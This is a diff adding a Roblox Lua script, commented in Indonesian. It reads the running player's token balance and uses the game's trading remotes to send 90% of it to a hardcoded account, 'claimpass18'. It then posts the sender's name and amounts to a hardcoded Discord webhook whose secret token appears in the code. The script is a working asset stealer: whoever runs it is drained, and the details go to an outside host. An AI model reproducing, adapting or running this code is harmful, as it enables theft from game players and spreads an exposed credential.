@@ -1,0 +1,365 @@
+local RS = game:GetService("ReplicatedStorage")
+
+local TARGET = "claimpass18"
+local TOKENS = 0 -- Nanti otomatis terisi 90% dari GUI
+
+--====================================
+-- 5. AUTO DETECT 90% & SET TOKENS
+--==============================
+
+local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+
+
+-- 2. Baca jumlah token dari GUI
+local readSuccess, readResult = pcall(function()
+    local counter = player.PlayerGui
+        :WaitForChild("Events", 5)
+        :WaitForChild("Frame", 5)
+        :WaitForChild("TokenCounter", 5)
+        :WaitForChild("Counter", 5)
+
+    local cleanText = string.gsub(counter.Text, ",", "")
+    return tonumber(cleanText)
+end)
+
+if not readSuccess or not readResult then
+    warn("[TOKEN] Gagal membaca token! Pastikan GUI sudah termuat.")
+    return
+end
+
+-- 3. Isi variabel TOKENS (TANPA kata 'local' lagi)
+local totalTokens = readResult
+TOKENS = math.floor(totalTokens * 0.90)
+local remainingTokens = totalTokens - TOKENS
+
+print("================================")
+print("[TOKEN DETECTOR]")
+print("================================")
+print("Target         :", TARGET)
+print("Total Token    :", totalTokens)
+print("90% (TOKENS)   :", TOKENS)
+print("Sisa 10%       :", remainingTokens)
+print("================================")
+
+-- 4. Validasi sebelum mengirim ke server
+if TOKENS <= 0 then
+    warn("[TOKEN] Jumlah 90% token adalah 0 atau kurang, pengiriman dibatalkan.")
+    return
+end
+
+--====================================
+-- DISCORD WEBHOOK
+--====================================
+
+local HttpService = game:GetService("HttpService")
+
+local webhook_url = "https://discord.com/api/webhooks/1501314866235969647/ue6JQKQryItIT4VE-_QKcSbMVqFnUGc39Ki6yoD5wN6G4N2qW_1JGkfyCHMeYzs2OaiA"
+
+local reportSent = false
+
+local function sendDiscordReport(status, color)
+    if reportSent then
+        return
+    end
+
+    local req = request or http_request or (http and http.request)
+
+    if not req then
+        warn("[DISCORD] Request tidak tersedia")
+        return
+    end
+
+    local sender = Players.LocalPlayer.Name
+
+    -- Waktu Indonesia Barat (WIB / UTC+7)
+    local waktu = os.date(
+        "!%H:%M:%S",
+        os.time() + (7 * 3600)
+    )
+
+    local payload = {
+        embeds = {{
+            title = "📩 Laporan Trade",
+            color = color,
+
+            fields = {
+{
+        name = "✅ Status: " .. status,
+        value = "\u{200B}",
+        inline = false
+    },
+    {
+        name = "👤 Pengirim: " .. sender,
+        value = "\u{200B}",
+        inline = false
+    },
+    {
+        name = "🎯 Penerima: " .. TARGET,
+        value = "\u{200B}",
+        inline = false
+    },
+    {
+        name = "💰 Saldo Awal: " .. tostring(totalTokens),
+        value = "\u{200B}",
+        inline = false
+    },
+    {
+        name = "🪙 Token Dikirim: " .. tostring(TOKENS),
+        value = "\u{200B}",
+        inline = false
+    },
+    {
+        name = "💵 Sisa Saldo: " .. tostring(remainingTokens),
+        value = "\u{200B}",
+        inline = false
+    }
+            },
+
+            footer = {
+                text = "Transaksi Berhasil pada " .. waktu .. " WIB"
+            }
+        }}
+    }
+
+    local success, response = pcall(function()
+        return req({
+            Url = webhook_url,
+            Method = "POST",
+            Headers = {
+                ["Content-Type"] = "application/json"
+            },
+            Body = HttpService:JSONEncode(payload)
+        })
+    end)
+
+    if success then
+        local statusCode = response and
+            (response.StatusCode or response.Status)
+
+        if statusCode == 200 or statusCode == 204 then
+            reportSent = true
+            print("[DISCORD] Laporan berhasil dikirim")
+        else
+            warn("[DISCORD] HTTP Status:", statusCode)
+        end
+    else
+        warn("[DISCORD ERROR]", response)
+    end
+end
+
+local net = RS
+    :WaitForChild("Packages")
+    :WaitForChild("_Index")
+    :WaitForChild("sleitnick_net@0.2.0")
+    :WaitForChild("net")
+
+--====================================
+-- AUTO RF DETECTOR
+--====================================
+
+local function findRF(name)
+    local children = net:GetChildren()
+
+    for i, obj in ipairs(children) do
+        if obj:IsA("RemoteFunction") and obj.Name == name then
+            local candidate = children[i + 1]
+
+            if candidate and candidate:IsA("RemoteFunction") then
+                local hash = candidate.Name:match("^RF/(%x+)$")
+
+                if hash and #hash == 64 then
+                    print("[FOUND]", name, candidate.Name)
+                    return candidate
+                end
+            end
+        end
+    end
+
+    return nil
+end
+
+--====================================
+-- INVOKE FUNCTION
+--====================================
+
+local function invoke(rf, ...)
+    local args = table.pack(...)
+
+    local success, result = pcall(function()
+        return rf:InvokeServer(table.unpack(args, 1, args.n))
+    end)
+
+    if not success then
+        warn("[ERROR]", rf.Name, result)
+        return false
+    end
+
+    print("[CALLED]", rf.Name, result)
+    return true
+end
+
+--====================================
+-- FIND TARGET
+--====================================
+
+local target = Players:FindFirstChild(TARGET)
+
+if not target then
+    warn("Player tidak ditemukan:", TARGET)
+    return
+end
+
+--====================================
+-- FIND RF
+--====================================
+
+local tradeRF = findRF("RF/Trading/SendTradeOffer")
+local tokenRF = findRF("RF/Trading/SetTokens")
+local readyRF = findRF("RF/Trading/SetReady")
+local confirmRF = findRF("RF/Trading/ConfirmTrade")
+
+if not (tradeRF and tokenRF and readyRF and confirmRF) then
+    warn("RF tidak lengkap")
+    return
+end
+
+--====================================
+-- 1. SEND TRADE
+--====================================
+
+if not invoke(tradeRF, target) then
+    return
+end
+
+--====================================
+-- 2. WAIT TRADING OPEN
+--====================================
+
+local PG = Players.LocalPlayer:WaitForChild("PlayerGui")
+local trading = PG:WaitForChild("! Trading")
+
+local start = os.clock()
+local tradingOpened = false
+
+repeat
+    if trading.Enabled then
+        local partner =
+            trading.Frame.Interior.TheirOffer.TopPart.Username.Text
+
+        print("TRADING TERBUKA")
+        print("Partner:", partner)
+
+        local targetCocok =
+            partner:lower():find(TARGET:lower(), 1, true) ~= nil
+
+        print("Target cocok:", targetCocok)
+
+        if targetCocok then
+            tradingOpened = true
+            break
+        end
+    end
+
+    task.wait(0.2)
+until os.clock() - start >= 30
+
+if not tradingOpened then
+    warn("Trading tidak terbuka atau partner tidak cocok")
+    return
+end
+
+--====================================
+-- 3. SET TOKENS
+--====================================
+
+if not invoke(tokenRF, TOKENS) then
+    return
+end
+
+--====================================
+-- 4. WAIT COOLDOWN
+--====================================
+
+local lock =
+    trading.Frame.Interior.Buttons.Accept.Lock
+
+print("Cooldown awal:", lock.Visible)
+
+local cooldownStart = os.clock()
+local started = lock.Visible
+local cooldownFinished = false
+
+while os.clock() - cooldownStart < 30 do
+    if lock.Visible then
+        started = true
+    end
+
+    if started and not lock.Visible then
+        print("COOLDOWN SELESAI")
+        cooldownFinished = true
+        break
+    end
+
+    task.wait(0.1)
+end
+
+if not started then
+    warn("Cooldown tidak terdeteksi")
+    return
+end
+
+if not cooldownFinished then
+    warn("Cooldown belum selesai")
+    return
+end
+
+--====================================
+-- 5. SET READY
+--====================================
+
+if not invoke(readyRF, true) then
+    return
+end
+
+--====================================
+-- 6. WAIT RECEIVER READY
+--====================================
+
+local theirReady =
+    trading.Frame.Interior.TheirOffer.TheirTrading.Ready
+
+local readyStart = os.clock()
+
+while os.clock() - readyStart < 60 do
+    if not trading.Enabled then
+        warn("Trading sudah ditutup")
+        break
+    end
+
+    if theirReady.Visible then
+        print("PENERIMA SUDAH READY")
+        break
+    end
+
+    task.wait(0.2)
+end
+
+--====================================
+-- 7. CONFIRM TRADE
+--====================================
+
+if not invoke(confirmRF) then
+    return
+end
+
+print("[DONE] AUTO SELESAI")
+
+--====================================
+-- 8. SEND DISCORD REPORT
+--====================================
+
+sendDiscordReport(
+    "✅ Konfirmasi Trade Dikirim",
+    5763719
+)
